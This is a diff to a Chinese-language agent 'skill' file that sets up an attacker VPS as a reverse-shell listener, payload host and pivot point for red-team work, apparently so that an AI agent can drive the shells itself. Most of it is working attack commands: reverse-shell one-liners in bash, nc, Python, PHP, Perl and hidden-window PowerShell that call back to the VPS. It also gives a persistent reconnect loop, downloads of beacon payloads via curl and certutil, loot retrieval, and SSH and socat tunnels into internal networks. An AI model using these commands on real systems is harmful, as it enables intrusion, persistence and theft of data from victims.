@@ -3,10 +3,19 @@ name: vps-reverse-shell
 description: 用自建 VPS（<你的VPS_IP>，SSH 私钥登录）做反弹 Shell 落地与中转：9000-9999 端口监听、非交互会话驱动、载荷投递、反向隧道
 whenToUse: 目标无法回连本机 / 需要公网固定监听端口 / 需要长期在线跳板 / 需要让智能体自己下发命令到反弹 Shell
 role: exploit
+phase: post
 enabled: true
+caps: [vps.listener, vps.reverse-shell]
+asserts:
+  - env: REDTEAM_VPS_HOST
+  - env: REDTEAM_VPS_KEY
 ---
 
-# VPS 中转与反弹 Shell（<你的VPS_IP>）
+> **路径写法（v2）**：本机工具一律写 `{{bin:名字}}`，目录写 `{{dir:名字}}`，由 runner 从
+> `config.json` 解析；外置机（VPS/目标）的地址写 `{{REDTEAM_VPS_HOST}}` 这类令牌，由 `config.env` 注入。
+> 目标机上执行的路径（`/bin/sh`、`/etc/passwd`）保持原样，并在该行注明 `[target]`。
+
+# VPS 中转与反弹 Shell（{{REDTEAM_VPS_HOST}}）
 
 自建公网 VPS 作为**反弹 Shell 落地端 + 载荷投递点 + 内网中转跳板**。目标只需要能访问互联网，
 把 shell 弹到 VPS 的 9000-9999 端口；智能体通过 tmux 会话**非交互地**下发命令并读回输出。
@@ -23,11 +32,11 @@ enabled: true
 ## 资产与凭据
 
 ```
-主机    : <你的VPS_IP>（腾讯云，Ubuntu 24.04，2C2G，主机名 <VPS 主机名>）
+主机    : {{REDTEAM_VPS_HOST}}（腾讯云，Ubuntu 24.04，2C2G，主机名 <VPS 主机名>）
 用户    : ubuntu（sudo 免密）
-私钥    : ~/.dsh/redteam/toolkit/vps/id_rsa          ← 权限 600，不要复制进仓库/聊天
+私钥    : {{bin:vps}}          ← 权限 600，不要复制进仓库/聊天
 可用端口: 9000-9999                                   ← 云安全组只放了这一段
-工具脚本: ~/.dsh/redteam/toolkit/vps/vps.sh
+工具脚本: {{bin:vps}}
 ```
 
 **密钥纪律**：私钥只在上面这个路径。任何情况下不要把私钥内容写进技能文件、报告、仓库或对话。
@@ -38,7 +47,7 @@ enabled: true
 ## 快速开始
 
 ```bash
-VPS=~/.dsh/redteam/toolkit/vps/vps.sh
+VPS={{bin:vps}}
 
 $VPS status                 # 看 VPS 状态、剩余端口、现有会话
 $VPS listen                 # 自动挑一个空闲端口开监听（也可 $VPS listen 9000）
@@ -74,24 +83,24 @@ $VPS kill 9000                     # 用完必须清理
 
 ```bash
 # Bash（最常用）
-bash -c 'bash -i >& /dev/tcp/<你的VPS_IP>/9000 0>&1'
-bash -c 'exec bash -i &>/dev/tcp/<你的VPS_IP>/9000 <&1'
+bash -c 'bash -i >& /dev/tcp/{{REDTEAM_VPS_HOST}}/9000 0>&1'
+bash -c 'exec bash -i &>/dev/tcp/{{REDTEAM_VPS_HOST}}/9000 <&1'
 
 # nc 系（有 -e 的版本）
-nc <你的VPS_IP> 9000 -e /bin/bash
-rm -f /tmp/f; mkfifo /tmp/f; cat /tmp/f | /bin/bash -i 2>&1 | nc <你的VPS_IP> 9000 > /tmp/f
+nc {{REDTEAM_VPS_HOST}} 9000 -e /bin/bash
+rm -f /tmp/f; mkfifo /tmp/f; cat /tmp/f | /bin/bash -i 2>&1 | nc {{REDTEAM_VPS_HOST}} 9000 > /tmp/f
 
 # Python（无 nc 时的兜底，兼容 python2/3）
-python3 -c 'import socket,subprocess,os;s=socket.socket();s.connect(("<你的VPS_IP>",9000));[os.dup2(s.fileno(),f) for f in (0,1,2)];subprocess.call(["/bin/bash","-i"])'
+python3 -c 'import socket,subprocess,os;s=socket.socket();s.connect(("{{REDTEAM_VPS_HOST}}",9000));[os.dup2(s.fileno(),f) for f in (0,1,2)];subprocess.call(["/bin/bash","-i"])'
 
 # PHP（Web 侧 getshell 后常用）
-php -r '$s=fsockopen("<你的VPS_IP>",9000);exec("/bin/bash -i <&3 >&3 2>&3");'
+php -r '$s=fsockopen("{{REDTEAM_VPS_HOST}}",9000);exec("/bin/bash -i <&3 >&3 2>&3");'
 
 # Perl
-perl -e 'use Socket;$i="<你的VPS_IP>";$p=9000;socket(S,PF_INET,SOCK_STREAM,getprotobyname("tcp"));connect(S,sockaddr_in($p,inet_aton($i)));open(STDIN,">&S");open(STDOUT,">&S");open(STDERR,">&S");exec("/bin/sh -i");'
+perl -e 'use Socket;$i="{{REDTEAM_VPS_HOST}}";$p=9000;socket(S,PF_INET,SOCK_STREAM,getprotobyname("tcp"));connect(S,sockaddr_in($p,inet_aton($i)));open(STDIN,">&S");open(STDOUT,">&S");open(STDERR,">&S");exec("/bin/sh -i");'
 
 # Windows PowerShell
-powershell -nop -w hidden -c "$c=New-Object Net.Sockets.TCPClient('<你的VPS_IP>',9000);$s=$c.GetStream();[byte[]]$b=0..65535|%{0};while(($i=$s.Read($b,0,$b.Length)) -ne 0){$d=(New-Object Text.ASCIIEncoding).GetString($b,0,$i);$r=(iex $d 2>&1|Out-String);$r2=$r+'PS '+(pwd).Path+'> ';$sb=([Text.Encoding]::ASCII).GetBytes($r2);$s.Write($sb,0,$sb.Length)}"
+powershell -nop -w hidden -c "$c=New-Object Net.Sockets.TCPClient('{{REDTEAM_VPS_HOST}}',9000);$s=$c.GetStream();[byte[]]$b=0..65535|%{0};while(($i=$s.Read($b,0,$b.Length)) -ne 0){$d=(New-Object Text.ASCIIEncoding).GetString($b,0,$i);$r=(iex $d 2>&1|Out-String);$r2=$r+'PS '+(pwd).Path+'> ';$sb=([Text.Encoding]::ASCII).GetBytes($r2);$s.Write($sb,0,$sb.Length)}"
 ```
 
 **URL 编码**：走 Web 漏洞（命令注入/RCE）时把 payload 整体 URL 编码后再传参，避免 `&`、`>` 被截断。
@@ -120,25 +129,25 @@ export TERM=xterm; export SHELL=/bin/bash; stty rows 40 cols 160
 ```bash
 $VPS sh "tmux new-session -d -s rt-pty -t '' 'socat file:\`tty\`,raw,echo=0 tcp-listen:9000,reuseaddr'"
 # 目标侧
-socat exec:'bash -li',pty,stderr,setsid,sigint,sane tcp:<你的VPS_IP>:9000
+socat exec:'bash -li',pty,stderr,setsid,sigint,sane tcp:{{REDTEAM_VPS_HOST}}:9000
 ```
 
 掉线自动重连（目标侧循环）：
 
 ```bash
-while true; do bash -c 'bash -i >& /dev/tcp/<你的VPS_IP>/9000 0>&1'; sleep 10; done &
+while true; do bash -c 'bash -i >& /dev/tcp/{{REDTEAM_VPS_HOST}}/9000 0>&1'; sleep 10; done &
 ```
 
 ## 载荷投递（VPS 当文件中转）
 
 ```bash
-$VPS serve 9100 ~/rt/payloads        # VPS 上起 HTTP 服务
+$VPS serve 9100 {{dir:payloads}}        # VPS 上起 HTTP 服务
 $VPS push ./suo5 /home/ubuntu/rt/payloads/
 # 目标侧（Linux）
-curl -O http://<你的VPS_IP>:9100/suo5  或  wget http://<你的VPS_IP>:9100/suo5
+curl -O http://{{REDTEAM_VPS_HOST}}:9100/suo5  或  wget http://{{REDTEAM_VPS_HOST}}:9100/suo5
 # 目标侧（Windows）
-certutil -urlcache -split -f http://<你的VPS_IP>:9100/beacon.exe C:\Windows\Temp\a.exe
-powershell -c "iwr http://<你的VPS_IP>:9100/beacon.exe -OutFile C:\Windows\Temp\a.exe"
+certutil -urlcache -split -f http://{{REDTEAM_VPS_HOST}}:9100/beacon.exe C:\Windows\Temp\a.exe
+powershell -c "iwr http://{{REDTEAM_VPS_HOST}}:9100/beacon.exe -OutFile C:\Windows\Temp\a.exe"
 ```
 
 **取回战利品**：`$VPS get /home/ubuntu/rt/loot/dump.zip ~/.dsh/redteam/engagements/<靶标>/runs/`
@@ -149,8 +158,8 @@ powershell -c "iwr http://<你的VPS_IP>:9100/beacon.exe -OutFile C:\Windows\Tem
 
 ```bash
 # 反向隧道：VPS:9200 → 目标内网 10.0.0.5:8080（在目标上执行）
-ssh -R 9200:10.0.0.5:8080 -N -f -o StrictHostKeyChecking=no -i <目标上的密钥> ubuntu@<你的VPS_IP>
-# 之后本机经 VPS 访问：ssh -L 8080:127.0.0.1:9200 ubuntu@<你的VPS_IP>
+ssh -R 9200:10.0.0.5:8080 -N -f -o StrictHostKeyChecking=no -i <目标上的密钥> ubuntu@{{REDTEAM_VPS_HOST}}
+# 之后本机经 VPS 访问：ssh -L 8080:127.0.0.1:9200 ubuntu@{{REDTEAM_VPS_HOST}}
 
 # socat 端口转发（VPS 上）
 $VPS sh "tmux new-session -d -s fwd-9200 'socat TCP-LISTEN:9200,reuseaddr,fork TCP:10.0.0.5:8080'"
@@ -171,7 +180,7 @@ WebShell 场景配合技能 `suo5-tunnel`：把 suo5 客户端放本机，服务
 
 | 现象 | 处理 |
 | --- | --- |
-| 目标回连不上 | 先确认监听真在：`$VPS sessions` + `$VPS sh "ss -ltnp \| grep <port>"`；再确认目标出网（目标上 `curl -s http://<你的VPS_IP>:<port>` 若返回连接成功说明端口可达） |
+| 目标回连不上 | 先确认监听真在：`$VPS sessions` + `$VPS sh "ss -ltnp \| grep <port>"`；再确认目标出网（目标上 `curl -s http://{{REDTEAM_VPS_HOST}}:<port>` 若返回连接成功说明端口可达） |
 | 端口在范围外/换端口 | 云安全组只放了 9000-9999，超范围必失败 |
 | 反复掉线 | 目标侧加 `while true` 重连循环；或用 socat 全 TTY 方案 |
 | 有回显但命令不执行 | payload 被 URL 截断（`&`/`>`），整体 URL 编码 |
